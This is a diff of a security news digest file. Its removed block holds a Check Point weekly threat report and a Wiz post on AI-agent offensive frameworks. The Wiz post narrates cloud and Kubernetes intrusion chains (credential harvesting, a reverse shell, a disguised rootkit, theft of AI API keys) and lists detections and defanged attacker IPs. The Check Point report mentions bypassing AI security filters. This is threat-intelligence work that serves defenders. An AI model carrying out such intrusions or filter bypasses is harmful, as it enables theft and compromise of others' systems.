+### [Deloitte Confirms Data Breach Exposing US Employees](https://news.google.com/rss/articles/CBMikgFBVV95cUxNLU5TTDY3dXA2ZXJZUFdOMFdXSzJZenl2cVBLaHViM1VtMmpnZURoWlhrWWRHb3FmVkc3VF9KaS05N0FWamhkaFRuNG9sNDh3OW8xMlFsWFZzNWxhY1BaZm04UXoyVXRIZE1BczJ4THJsd1BJWkpWbDc2OTNGQ0J5OW1Ec0NaR1ZfY0d4MVhqT0Mwdw?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
 
-### [Deloitte Confirms Data Breach Exposing US Employees](https://news.google.com/rss/articles/CBMikgFBVV95cUxNLU5TTDY3dXA2ZXJZUFdOMFdXSzJZenl2cVBLaHViM1VtMmpnZURoWlhrWWRHb3FmVkc3VF9KaS05N0FWamhkaFRuNG9sNDh3OW8xMlFsWFZzNWxhY1BaZm04UXoyVXRIZE1BczJ4THJsd1BJWkpWbDc2OTNGQ0J5OW1Ec0NaR1ZfY0d4MVhqT0Mwdw?oc=5)
+### [Deloitte Says US Employee Payroll Data Affected By Cybersecurity Incident](https://news.google.com/rss/articles/CBMitAFBVV95cUxQLWRSNGd5V3hJMGJsNHBoVmthallYWnhsS1J4NHVjZThvZzVmREtIb0h2cFZaRTA2VnpfbFlWaFE3bVZnbzhPRTlGSURrZVlDWjZKakpfTkhNbS1oSm9ZdmJBZnpDdEFnTUpZRTNRd2VpVUFnLTByMUtDTXN0Q0VSdXljalNETllGemQwVWVSQk5TSzdUYmZNazRDZlRnNjl4T0ROVW43VjlKc3lEZUxZdnlzUlLSAbwBQVVfeXFMTmVmZXQxSUZXTmJzYkI4amgwell6Nnota3FSd0pwTnQycU8zeVBsMUN4Z3prMU9xaUYtZzRpbVoyQjJTbDBULXN6Y0xYTGxvUGhwUVZhLWhkVVpYcWVYZUxzZVJLSzhKcmc0eUx5OU5FUGU5Q0VweTVNV1U1U25DRS1BS0cwQXVmRFYzMkhYbHV4dWdhNXluWFlFTzBJQlBmbHczN0hwNzlfYmFyNmdoZkxQZ2g2MllEQ0IxbFc?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
 
@@ -25907,8 +25869,8 @@ To explore all 10 failure modes and the GSF-Risk Framework, read the full Zero T
 
 The post Zero Trust Is Not Enough for AI Security: How Agents Fail Together appeared first on Check Point Research.
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Blog · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Threat Research · Fortinet
 Evidence: first-party · 3 sources · full text
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
@@ -25965,8 +25927,8 @@ DLL
 
 e4840cb02b11002f67bf6bc72b731916d57376ec435c4c62f4ac5bf7ce3078f7 c592c49c046d89dcbe40d33bea666c6ea2aeba47787be6604f704c1f27b2b86b
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Threat Research · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Blog · Fortinet
 Evidence: first-party · 3 sources · full text
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
@@ -30205,10 +30167,6 @@ In October 2026, TrendAI reported on an attack against organizations mostly loca
 
 Figure 2: How the human's role shrinks from Level 3 to Level 5, featuring LAMEHUG, a retail skimming campaign, and CyberStrikeAI (Source: Recorded Future)
 
-### [Massive GitHub Infostealer Campaign Faked Legitimacy for Months](https://www.darkreading.com/application-security/github-infostealer-campaign-faked-legitimacy-months)
-2026-12-08 · Dark Reading
-Evidence: press · single source · no text
-
 ### [UN refugee agency pleads with hackers not to release health data of 140,000 people](https://www.bitdefender.com/en-us/blog/hotforsecurity/un-refugee-hackers-release-health-data-140-000-people)
 2026-12-08 · Graham Cluley
 Evidence: press · single source · full text
@@ -34155,12 +34113,12 @@ TFG later revealed that customer data was breached in the incident.
 
 Image credit: mailcaroline / Shutterstock.com
 
-### [Cloud sovereignty without compromise: a playbook for trusted innovation](https://news.google.com/rss/articles/CBMipgFBVV95cUxPcm9GQlB1M01yc2lwSkxDWktMby1TNVo3amVkYnNsazk0NUY1RWJRZlROc1Ntb0RWZ3lJNk1NWFBwWjZISnpqRmlrZG0tZGhNc3FIWU05WTRoM2M1aVMyS0d5T0lySXlPSzBJSTRzVlE5YV9LNFVrck9PXzdHU3dPOURyaHFqX1JGSUhnSDFsLXFpRmFHdXRLbTJoMS1JMDkxd2hoNl93?oc=5)
-2026-12-04 · Google News: PwC · PwC
-Evidence: aggregator · aggregator only · no text
-
 ### [Accenture Probes Ransomware Claims and Client Data Risks](https://news.google.com/rss/articles/CBMilAFBVV95cUxQYlZCUVhVdVQzSS1XWUdjam9JUklNSGI2aF94WGloYWF3YmhDMElqaVZrX0ZiaUFEVDlLZ0g3dDJGTTdSVUxvdWpuRFB5ZXdQRkZDVXRzQWdBZHR0QmRCUzZ1X1hONUljWVhPVVdSYjBGMlVlakNwWFppZHU3Wl9JallPdkx2LXVvSzR2ZXJZTlVOdHpN?oc=5)
 2026-12-04 · Google News: Accenture · Accenture
+Evidence: aggregator · aggregator only · no text
+
+### [Cloud sovereignty without compromise: a playbook for trusted innovation](https://news.google.com/rss/articles/CBMipgFBVV95cUxPcm9GQlB1M01yc2lwSkxDWktMby1TNVo3amVkYnNsazk0NUY1RWJRZlROc1Ntb0RWZ3lJNk1NWFBwWjZISnpqRmlrZG0tZGhNc3FIWU05WTRoM2M1aVMyS0d5T0lySXlPSzBJSTRzVlE5YV9LNFVrck9PXzdHU3dPOURyaHFqX1JGSUhnSDFsLXFpRmFHdXRLbTJoMS1JMDkxd2hoNl93?oc=5)
+2026-12-04 · Google News: PwC · PwC
 Evidence: aggregator · aggregator only · no text
 
 ### [Phishing Defense During Critical Service Outages](https://cofense.com/blog/phishing-defense-during-critical-service-outages)
@@ -36278,10 +36236,6 @@ Among the most common or highest-grossing for cybercriminals include investment 
 Social media companies earned nearly £3.8bn ($5.2bn) in revenue from malicious ads in Europe last year, off the back of almost one trillion impressions, according to a Juniper Research study published in February.
 
 “Scam adverts will stay on these services until they cost more than they earn,” argued Frost “Whether through fines or contributions to reimbursement, the cost of the harm must fall on the providers that profit from it.”
-
-### [Hackers have a new AI tool called ARTEX that turns one person into an army of hackers. It's causing global chaos.](https://news.google.com/rss/articles/CBMiugFBVV95cUxPc1lfMV9XaXFrWFd6elFDRnU1NGVNd2N4WngwMWRxWmlobFpQeXdTRjV5bjhfU1QwV1VlbWwtWWUxVjlISDlJd29TdzRJUUxTd3Zpd3k4bXNzUmRsa1NPN0Ixb0NGMnozYWdNOG5CcUU1VEZLX3VVRjRqZlNqc1duYUFFOUtXUlBfS002anEzWUluNkx2amotMjVvek0yVVUyUUFYR09IMEdxZm0tTnpjVkdETG5LZ0tfd2c?oc=5)
-2026-12-03 · Google News: Optiv · Optiv
-Evidence: aggregator · aggregator only · no text
 
 ### [Accenture and Foxconn hit by INC and WhiteArmor Ransomware Gangs in separate Cyberattacks](https://news.google.com/rss/articles/CBMiyAFBVV95cUxOdnJBVG5PbllJTVpOWEpGX3NtcEllelQyQkpPeUpQT0hqZFV0dlhFOC1pS2lYOEgwell0YlhZY0ZyNmVjQlRoUUY2RGpybnMwMndTSmpEbHZuTFphd3paRGNlTlo4V1p2dU5BNTQxdkczVHpKcWFuaHVfOWpOcVp1NzNmdUFaWERLalBPZ1JOa0JOejJNb1poWV9wRjcwdGJxc0tNMXdoVExnbTRWTVRaR2l3cGZnOVY0ZDljWmpRM1lGM3hKdExvVQ?oc=5)
 2026-12-03 · Google News: Accenture · Accenture
@@ -41837,16 +41791,16 @@ Advance-fee scams, where victims pay an upfront fee or deposit for goods or serv
 
 “The financial services sector cannot tackle this threat alone. We need stronger obligations on technology and telecommunications firms so that every sector exploited by fraudsters is held accountable and plays its part in preventing harm.”
 
-### [Beyond vendor due diligence: building operational resilience across supply chains | EY - US](https://news.google.com/rss/articles/CBMirgFBVV95cUxOdHVTd0lnQlJpRHhjd29WZGVod2gycVV0dEg0Q19HeGZ5aFFaVTdGUkJzbkRRRktLYWdDOHc2X0Z3V0k3RWg2MDNxSDVhYml2aDVHSXFvM3pKeDRzQUN5b3kxenFKLXFKeXdETU42ZGZQUWluc0NINHRPV3Y3VDhlR01rQUFiYkV1XzlKcDFZcHRDQVQ5Ylh4UkRkYnAyV2xIT2t1MllRWmQ0clFjb1E?oc=5)
-2026-11-25 · Google News: EY · EY
-Evidence: aggregator · aggregator only · no text
-
 ### [9Questions — Michael Crean, SonicWall — How freaked out should PE and portcos be about cyberattacks?](https://news.google.com/rss/articles/CBMifkFVX3lxTE9oNzdlQU9qRDFZbDFSM1Z4WE5GRHFjdzdid1gxeTVQNER4cE5PNHZmMUlnNU1DeWxGalBpY0tMbVUwanpHWlhKbFpRQWZoZWJtTmlTVEdwU2ZQdlpvUjZWV2FHekhaby1VdTREWXZBOHE2Wjd6ZnozdHdKdEMwdw?oc=5)
 2026-11-25 · Google News: SonicWall · SonicWall
 Evidence: aggregator · aggregator only · no text
 
 ### [Fake Minecraft Mod Steals Players' Session Tokens and Deploys Python Infostealer](https://news.google.com/rss/articles/CBMiYEFVX3lxTE12ZzcyZnJrbG9aei1YcEl6YU9NMkZKVXRoOC1ZQkFDTjQ0S0hvSHJ2Qy00cE5WWDRieEUyaEc1VFVZZ25qYXFSYlRnMW11SkRnUmZvMFNTbGpfTmJPeXU1MdIBZkFVX3lxTE5aUDlfeWZWV3NoV0hoemEwal95OGMzVFlFWjFkbjRHWjBTbGkzMXRSTzRpWVJET1J5My04NlVldEdDVzFRQkpzZV91dDZiMk9oR1l0U3A0b1ZXQUE5cUp4NWNhbUJRZw?oc=5)
 2026-11-25 · Google News: SonicWall · SonicWall
+Evidence: aggregator · aggregator only · no text
+
+### [Beyond vendor due diligence: building operational resilience across supply chains | EY - US](https://news.google.com/rss/articles/CBMirgFBVV95cUxOdHVTd0lnQlJpRHhjd29WZGVod2gycVV0dEg0Q19HeGZ5aFFaVTdGUkJzbkRRRktLYWdDOHc2X0Z3V0k3RWg2MDNxSDVhYml2aDVHSXFvM3pKeDRzQUN5b3kxenFKLXFKeXdETU42ZGZQUWluc0NINHRPV3Y3VDhlR01rQUFiYkV1XzlKcDFZcHRDQVQ5Ylh4UkRkYnAyV2xIT2t1MllRWmQ0clFjb1E?oc=5)
+2026-11-25 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
 
 ### [Risky Bulletin: Hackers breach CIA OSINT system](https://risky.biz/RBNEWS638/)
@@ -43320,896 +43274,6 @@ The first space race ended with the Cold War, but now that geopolitical competit
 This is because thousands of new satellites are computers running software written by people. So is every lander, rover, and relay that follows them to the Moon. They also all have a connection to a ground station on Earth, which is connected to the internet. Therefore, as the second space race accelerates, the risk of cyberattacks affecting space operations is rising exponentially year after year.
 
 Figure 1: A Long March-10B carrier rocket takes off from China's Hainan province in July 2026 (Source: CNN)
-
-### [Between Two Nerds: Time for Five Eyes YOLO hacking](https://risky.biz/BTN191/)
-2026-11-24 · Risky Business News
-Evidence: press · single source · full text
-
-> This episode is also available on YouTube
-
-Risky Bulletin Podcast
-
-November 24, 2026
-
-Between Two Nerds: Time for Five Eyes YOLO hacking
-
-Presented by
-
-The Grugq
-
-Independent Security Researcher
-
-Tom Uren
-
-Policy & Intelligence
-
-In this edition of Between Two Nerds Tom Uren and The Grugq discuss whether noisy AI hacking is removing the incentive for Western intelligence agencies to operate carefully and covertly.
-
-This episode is also available on YouTube.
-
-Your browser does not support the audio element.
-
-Between Two Nerds: Time for Five Eyes YOLO hacking
-
-0:00 / 27:02
-
-Subscribe
-
-Brought to you by Ent AI
-
-Protect the people, secure the system.
-
-Show notes
-
-Josh Manders on X
-
-Jake Runzer on X
-
-Railway admits employee hacked competitor after AI model jumped the rails
-
-### [23rd November – Threat Intelligence Report](https://research.checkpoint.com/2026/23rd-november-threat-intelligence-report/)
-2026-11-23 · Check Point Research · Check Point
-Evidence: first-party · single source · full text
-
-> Check Point IPS provides protection against this threat (OpenJDK Base64 Decoder Memory Corruption PoC (CVE-2026-114938)) Drupal has released security updates addressing...
-
-For the latest discoveries in cyber research for the week of 23rd November, please download our Threat Intelligence Bulletin.
-
-TOP ATTACKS AND BREACHES
-
-The FBI has reportedly experienced a second cyber incident in recent months, this time targeting its National Crime Information Center (NCIC). The database shares records on fugitives, warrants, criminal histories, and missing persons among US law enforcement agencies. The attackers’ identities, entry method, and potential data exposure were not disclosed by the FBI.
-
-Japan’s RIKEN research institute, which operates one the world’s strongest supercomputers ‘Fugaku’, suspended operations after attackers breached its operations network and tampered with servers between November 10 and 13. The intrusion potentially exposed account information belonging to 4,597 users, including credentials that could provide access to external systems.
-
-The European Commission, the EU’s executive body, has suffered a cyberattack that disrupted internal systems for more than ten days. Affected services included payroll, health insurance, and translation systems. Officials claimed that they contained most of the disruption, and that the attack was assisted by AI tools.
-
-US-based cybersecurity and networking provider Infoblox has confirmed unauthorized access to company information through a compromised third-party data migration vendor. The breach reportedly involved sensitive customer data stored in a migration environment. Infoblox stated that its products and services were unaffected and did not disclose the number of customers impacted.
-
-AI THREATS
-
-Check Point Research has demonstrated how differences in capability between AI security filters and underlying language models can enable attackers to bypass safeguards. The analysis describes this limitation as gatekeeper asymmetry, drawing on prompt injection research and examples of security systems failing to recognize malicious inputs.
-
-Researchers analyzed a campaign involving a China-linked threat actor that used the AI-powered Cairn framework against East Asian universities. Autonomous agents discovered and exploited a previously unknown vulnerability in open-source medical imaging software, reportedly obtaining root privileges within approximately 11 minutes. The affected software has since been patched.
-
-Researchers examined TheMailer, an AI-powered phishing kit that uses language models to generate personalized emails and automatically rewrite messages to evade spam filters. Observed activity included a campaign involving nearly 25,000 emails and a target list exceeding 145,000 recipients. The effectiveness of these campaigns remains unverified.
-
-VULNERABILITIES AND PATCHES
-
-PHP has released security updates addressing seven critical vulnerabilities affecting PHP 8.2–8.5, including CVE-2026-129289 (CVSS 9.2). Under specific configurations, the flaws can enable unauthenticated remote code execution or privilege escalation. Fixed versions include 8.2.36, 8.3.37, 8.4.28, and 8.5.13. The issues affect PHP-FPM, session handling, and core runtime components.
-
-CVE-2026-129289 is prevented by the “HTTP Non Compliant” protocol anomaly protection. For full protection against this threat, make sure the “Non Compliant HTTP” inspection setting is active on the Gateway.
-
-NGINX has released security updates addressing five high-severity vulnerabilities, including CVE-2026-123007, that could allow unauthenticated attackers to execute commands under certain configurations. Researchers estimated that approximately 8.8 million services may remain exposed. Proof-of-concept exploitation has been demonstrated, but no confirmed attacks were reported.
-
-Check Point IPS provides protection against these threats (NGINX Remote Code Execution (CVE-2026-123007, CVE-2026-123633))
-
-Oracle and OpenJDK maintainers have released fixes for CVE-2026-114938, a high-severity vulnerability affecting Java’s Base64 decoding functionality on certain x86-64 systems. The flaw could allow unauthenticated attackers to execute arbitrary code remotely or crash vulnerable applications.
-
-Check Point IPS provides protection against this threat (OpenJDK Base64 Decoder Memory Corruption PoC (CVE-2026-114938))
-
-Drupal has released security updates addressing CVE-2026-132165, a critical vulnerability in its content management system. Under certain conditions, unauthenticated attackers could exploit the installation process to reinstall Drupal, take control of affected websites, or execute arbitrary code. Fixed versions include Drupal 10.6.22, 11.3.22, and 11.4.13.
-
-THREAT INTELLIGENCE REPORTS
-
-Check Point Research has reported a record 2,830 ransomware victims in Q3 2026, claimed by 117 ransomware brands, up from 91 in the previous quarter. The ten largest groups accounted for just 49% of victims, while average ransom payments fell 45% to slightly over $1 million.
-
-Check Point Research has identified a 28% increase in weekly cyberattacks against consumer goods and services organizations ahead of Black Friday 2026. Also, over 4,000 newly registered sales-related domains were found, alongside fake retail storefronts and delivery phishing websites.
-
-Researchers exposed how Russian cyberespionage group Cold Relic exploited a cloud compromise at one US organization to infiltrate another through trusted-contact impersonation. Across both intrusions, attackers stole employee directories, emails, cloud files, and credentials, using the information to develop convincing phishing messages targeting connected organizations.
-
-The post 23rd November – Threat Intelligence Report appeared first on Check Point Research.
-
-### [Agentic Attacks: In The Wild](https://www.wiz.io/blog/agentic-attacks-artex-offensive-ai-frameworks)
-2026-11-23 · Wiz Blog · Wiz
-Evidence: first-party · single source · full text
-
-> Wiz Defend includes detections for these patterns and attackers, some of which are outlined both this post and the advisory
-
-Wiz Research has been closely monitoring the evolving role of Agentic Offensive Frameworks in the threat landscape. We first covered this trend in our disclosure of attempts by Storm-0940, a Chinese-state aligned actor, to use ARTEX to conduct supply chain compromises into other software sectors. The next week, we shared the recurring fingerprints of agentic activity based on public and private cases. Then we closed out last month by sounding the alarm on Black October for AI Developer Platforms - linking nine disclosed incidents in an agentic attack trend.
-
-We’ve also worked with our internal partners at Google Threat Intelligence Group in their coverage of Agentic Offensive Frameworks and the Significant Threshold that Agentic Threat Activity has crossed.
-
-There has been explosive growth in successful agentic attacks, just in the last three weeks. Since publishing the Black October post, an additional twenty related incidents have been disclosed by vendors. Wiz’s CIRT has seen a 3x increase in engagement requests, matching the trend across the industry of overwhelming IR demand.
-
-Wiz customers should review the Threat Center Advisory on this topic: AI Agent Frameworks Driving Cloud Intrusions: ARTEX and Related Tooling Indicators. Wiz Defend includes detections for these patterns and attackers, some of which are outlined both this post and the advisory.
-
-Agentic Offensive Frameworks
-
-The activity we’ve observed since late September 2026 uses ARTEX, its public forks and rebrands, and other agentic tools with a similar design.
-
-ARTEX is only one of these frameworks: others seen in the wild include Cairn, CyberStrikeAI and HexStrike, alongside offensive use of generic harness like Hermes, as well as custom offensive harnesses. ARTEX is open source and has hundreds of forks. Activity attributed to “ARTEX” comes from multiple unrelated operators and should not be read as a single campaign or attributed to one threat actor.
-
-Cases
-
-Wiz Research and CIRT have been hunting, tracking, observing, and responding to a broad set of agentic offensive frameworks attacks, some successful. In addition to the examples we’ve previously shared, we wanted to provide some cases emblematic of what we’re seeing in this new threat environment.
-
-Opportunistic Campaigns Using Agentic Offensive Frameworks
-
-The first pattern we see is broad, seemingly opportunistic attacks by actors who have gone all-in on agentic offensive frameworks. These campaigns are frequently:
-
-Proxied through residential and ISP pools: Requests rotate through commercial residential proxy inventory, often a new exit for every single request. IP-based blocking and IOC sharing do very little.
-
-Noisy: These agents spray passwords, create canary accounts, hammer sign-up and password-reset flows, and probe every available endpoint. They also label their own work: pentest, probe, recon, and incrementing task numbers show up in user agents, resource names and usernames.
-
-Vector agnostic: The same operator will try stolen cloud keys, identity-provider OAuth flows, public sign-up flows, anonymous storage access and CI/CD trust, in parallel and across many organizations.
-
-Once a foothold is found, it is used to explore lateral movement, harvest credentials and exfiltrate data.
-
-We wanted to highlight a campaign, one of a dozen campaigns we’re tracking, which we have named "ARTEX-Harvester." We’ve clustered this campaign based on, among other signals, a distinctive boto3 build, incrementing Intent ID correlation cross-victim, and proxy pool usage overlap.
-
-Between late October and mid-November 2026 we tied it, at varying confidence, to activity at more than a dozen organizations. It demonstrates exactly the patterns we highlighted. Almost every request used a different residential or ISP proxy exit - across more than 220 IPs in a single target.
-
-Across the campaign, the same operator attempted:
-
-Abuse of stolen credentials
-
-Anonymous storage probing
-
-Abuse of public sign-up, password-reset and sign-in flows
-
-Identity-provider probing
-
-Among the numerous attempted footholds, one success shows how these attacks progress once initial access is achieved.
-
-Compromised VCS credentials allowed access to private repositories
-
-The attack pivoted from CI to the cloud environment by creating branches that abused CI workload identity trust relationships.
-
-Harvest workflows dumped CI-accessible secrets and Terraform state
-
-Those secrets and repositories were exfiltrated
-
-In parallel, the operator used a stolen service-account token from an application pod. That account could create privileged pods with the node's root filesystem mounted. The operator used that to deploy a "node-level collector" pod, which harvested the kubelet PKI and every projected service-account token on the node. One of those tokens, belonging to cert-manager, could read the ArgoCD secrets, leading to cluster-admin.
-
-Detection
-
-These attacks are far from stealthy. Wiz Issues captured this activity across a variety of rules that are agnostic to the usage of an Agentic Offensive Framework (see below).
-
-Additionally, artifacts were heavily marked with agentic offensive framework self-labeling behavior, including pentest-recon user agents, pentest-* workspaces and pods, and an incrementing task intent counter (pentest-iNNNNNN).
-
-Wiz Sensor caught the behavior within the cluster, including privileged container creation, nsenter, IMDS kube-env queries and drifted scripts reaching for cloud credentials.
-
-Targeted Attacks and Open Directories
-
-One of the more interesting byproducts of agentic offensive frameworks is a trend of poor operational security. ARTEX shipped with its web console exposed to the internet by default, often still on default credentials, and many operators never lock it down: Censys counted more than 1,400 exposed ARTEX consoles in early November.
-
-The result is a steady supply of exposed command-and-control panels and open directories for threat intelligence and security firms to analyze.
-
-Because these frameworks are agentic, those exposures reveal more than attacker actions. They capture the attack as a narrative: operator prompts, planner intents, agent transcripts and the model's own reasoning.
-
-Seeing Both Sides of an Attack
-
-This exposure occasionally grants something rare: both sides of the same intrusion. In some cases, we can pair our telemetry with the relevant attacker’s leaked logs and tools - granting a picture of not just what they did in a single incident, but what they did everywhere else, why they did it, and what they planned next.
-
-Here is one such anonymized case:
-
-Across four days in October, an attacker navigated two AWS accounts and seven EKS clusters:
-
-Initial foothold: a stolen Terraform-runner session read the kubelet kubeconfig, then created a privileged pod and a cluster-admin binding.
-
-CI compromise: remote code execution on the Jenkins controller opened a reverse shell to the attacker's server.
-
-Node persistence: a pod escape put a custom loader on the nodes. It was an ld.so.preload userland rootkit with a DNS-tunnel channel, disguised as a fontconfig service, and had zero detections on VirusTotal.
-
-Credential use off-platform: node, IRSA and Terraform-runner credentials were used from the attacker's own server to read Terraform state and Secrets Manager, and to open SSM sessions.
-
-The attacker’s open directory colors in the details, across over 3,000 exposed files.
-
-It shows activity outside the observed telemetry:
-
-Identity provider: forged admin tokens gave access to 3,392 users and their live session tokens.
-
-Bastion: beacons were pushed to 19 hosts, and the bastion's database was decrypted for 50 SSH private keys.
-
-CI/CD: GitHub Actions secrets were dumped, and the production Jenkinsfile was modified to run before its approval gate, exposing production secrets.
-
-It also shows more about the attacker’s operations:
-
-Command layer: CyberStrikeAI ran the operation. A csai- prefix is on nearly everything the attacker created (csai-escape pods, a csai-pentest-role IAM role, a csai-probe runner).
-
-Operator workspace: an ARTEX checkout sat alongside .claude, .grok and .agents directories. The same server ran ARTEX tooling against several other organizations that month, unsuccessfully.
-
-Reporting: the operator's own auto-generated Chinese language report masks the intrusion as an "authorised red-team pentest" and claims 58 findings.
-
-AI tools as targets: Anthropic API keys were harvested from 50 hosts, and employees' AI coding-assistant session histories were mined for production SSO credentials.
-
-Black October Q4
-
-Finally, let’s revisit “Black October for AI Developer Platforms.”
-
-Since publishing the blog post, disclosed incidents have more than tripled. While insufficient details have been shared to link all these incidents to any single actor, or even agentic offensive frameworks in some cases, there is a clear trend where attackers are using agentic offensive frameworks to target rich sources of LLM access and credentials.
-
-Where victims have disclosed a root cause, the entry points are familiar.
-
-Stolen or leaked credentials (Zeabur, Kernel, Lightning AI, Bitrise)
-
-Exposed or vulnerable services (Chainstack's default-credential Grafana, NEAR AI's SGLang RCE, Northflank's API zero-day)
-
-Tenant-isolation escapes (Railway, Phala, Dokploy).
-
-Increasingly, the way in was an upstream breach: keys and secrets stolen from one platform opened the next.
-
-The impact is just as consistent. Attackers go straight for environment variables and stored customer secrets, prioritizing AI provider and cloud keys that can be validated, resold or burned on LLM usage within hours.
-
-Recommendations
-
-Wiz’s AI Threat Readiness Framework is our blueprint for how to build a security program that can stay ahead of these attacks. Defenders must put AI to work in order to leverage their context advantage against attackers and enable real machine-speed defense against these new tools and tactics.
-
-Detections
-
-The following is a representative subset of generic rules that have been observed in relation to agentic offensive framework attacks:
-
-EC2 Instance Credentials Used Outside Of AWS
-
-ECS Task Credentials Used Outside Of AWS
-
-Unusual GetCallerIdentity Operation
-
-Unusual Mass Access Denied Activity
-
-Unusual Enumeration Activity by IAM User
-
-API Calls From Unusual Country
-
-API Calls by a Known Offensive Tool
-
-Cluster Accessed From an Unusual Country
-
-Unusual Mass Secret Value Retrieval
-
-Attempts To Create Access Token For Multiple Service Accounts
-
-IAM Role Assumed From New or Inactive Account
-
-Model access check behavior tied to previously seen attacks
-
-Azure Application Secret Used After Long Period of Inactivity
-
-GCP Service Account Key Used After A Long Period Of Inactivity
-
-IAM Access Key Used After Long Period of Inactivity
-
-Instance Created Access Token Used Outside GCP
-
-Permission To Impersonate Any Service Account Granted To Member
-
-Wiz has also developed a set of behavioral detections specific to this activity. Among others, these include:
-
-Session or Resource Name Matching an AI Offensive Tool Naming Pattern
-
-AI Offensive Tool Step Counter in Session or Resource Names
-
-Unusual Pagination Pattern by AWS Identity From New ASO
-
-Activity From AI Offensive Tool IP Address Seen In Organization
-
-AI Offensive Tool Activity Detected Via HTTP Endpoint
-
-We note that these rules are expected to be perishable, given the inherent pace of evolution and customization of these tools. Wiz Research continues to develop advanced detection of these attacks based on the behavioral patterns of agent-driven intrusions (their speed, breadth and systematic structure), which persist even as individual tools are renamed, rebranded or customized.
-
-IOCs
-
-Wiz has compiled over 200 publicly reported Black October IOCs in our wiz-research-iocs repository.
-
-The following are an assortment of IP addresses Wiz observed conducting attacks using agentic offensive frameworks. You can consume as a CSV from our wiz-research-iocs repository.
-
-IP Address
-
-Hosting Provider
-
-Category
-
-Observed (2026)
-
-192.236.187[.]90
-
-HostPapa
-
-Used with stolen credentials
-
-Nov 5 – 18
-
-104.223.50[.]72
-
-HostPapa
-
-Used with stolen credentials
-
-Nov 5 – 18
-
-107.172.5[.]167
-
-HostPapa
-
-Used with stolen credentials
-
-Nov 5 – 18
-
-107.173.104[.]66
-
-HostPapa
-
-Used with stolen credentials
-
-Nov 5 – 18
-
-130.94.102[.]111
-
-LIGHT NODE
-
-Used with stolen credentials
-
-Nov 8 – 18
-
-130.94.103[.]64
-
-LIGHT NODE
-
-Used with stolen credentials
-
-Nov 8 – 18
-
-130.94.109[.]218
-
-LIGHT NODE
-
-Used with stolen credentials
-
-Nov 8 – 18
-
-38.60.171[.]222
-
-LIGHT NODE
-
-Used with stolen credentials
-
-Nov 8 – 18
-
-172.86.80[.]80
-
-RouterHosting
-
-Used with stolen credentials
-
-Late Oct – Nov 22
-
-172.86.82[.]159
-
-RouterHosting
-
-Used with stolen credentials
-
-Late Oct – Nov 22
-
-172.86.82[.]160
-
-RouterHosting
-
-Used with stolen credentials
-
-Late Oct – Nov 22
-
-172.86.82[.]161
-
-RouterHosting
-
-Used with stolen credentials
-
-Late Oct – Nov 22
-
-172.86.82[.]163
-
-RouterHosting
-
-Used with stolen credentials
-
-Late Oct – Nov 22
-
-172.86.82[.]164
-
-RouterHosting
-
-Used with stolen credentials
-
-Late Oct – Nov 22
-
-172.86.82[.]178
-
-RouterHosting
-
-Used with stolen credentials
-
-Late Oct – Nov 22
-
-172.86.82[.]179
-
-RouterHosting
-
-Used with stolen credentials
-
-Late Oct – Nov 22
-
-118.107.19[.]99
-
-CTG Server
-
-Used with stolen credentials
-
-Nov 3 – 23
-
-137.220.202[.]200
-
-CTG Server
-
-Used with stolen credentials
-
-Nov 3 – 23
-
-134.122.173[.]40
-
-CTG Server
-
-Used with stolen credentials
-
-Nov 3 – 23
-
-134.122.163[.]240
-
-CTG Server
-
-Used with stolen credentials
-
-Nov 3 – 23
-
-143.92.37[.]131
-
-CTG Server
-
-Used with stolen credentials
-
-Nov 3 – 23
-
-68.166.169[.]20
-
-FDCservers
-
-Used with stolen credentials
-
-Nov 12 – 23
-
-134.222.209[.]136
-
-EGIHosting
-
-Used with stolen credentials
-
-Nov 12 – 23
-
-129.80.215[.]35
-
-Oracle Cloud
-
-Used with stolen credentials
-
-Nov 12 – 23
-
-129.121.162[.]36
-
-Oracle Cloud
-
-Used with stolen credentials
-
-Nov 12 – 23
-
-43.172.40[.]251
-
-Tencent Cloud
-
-Used with stolen credentials
-
-Nov 19 – 22
-
-129.226.56[.]74
-
-Tencent Cloud
-
-Used with stolen credentials
-
-Nov 19 – 22
-
-142.86.89[.]21
-
-Tencent Cloud
-
-Used with stolen credentials
-
-Nov 19 – 22
-
-168.143.104[.]44
-
-NTT
-
-Used with stolen credentials
-
-Nov 15 – 23
-
-103.27.80[.]145
-
-NTT
-
-Used with stolen credentials
-
-Nov 15 – 23
-
-216.203.20[.]186
-
-BL Networks
-
-Used with stolen credentials
-
-Nov 14 – 19
-
-66.179.31[.]32
-
-BL Networks
-
-Used with stolen credentials
-
-Nov 14 – 19
-
-8.208.101[.]210
-
-Alibaba Cloud
-
-Used with stolen credentials
-
-Sep 30 – Nov 22
-
-8.222.148[.]117
-
-Alibaba Cloud
-
-Used with stolen credentials
-
-Sep 30 – Nov 22
-
-47.79.40[.]236
-
-Alibaba Cloud
-
-Used with stolen credentials
-
-Sep 30 – Nov 22
-
-47.84.82[.]39
-
-Alibaba Cloud
-
-Used with stolen credentials
-
-Sep 30 – Nov 22
-
-47.79.89[.]122
-
-Alibaba Cloud
-
-Used with stolen credentials
-
-Sep 30 – Nov 22
-
-58.243.42[.]153
-
-China Unicom
-
-Used with stolen credentials
-
-Oct 31 – Nov 6
-
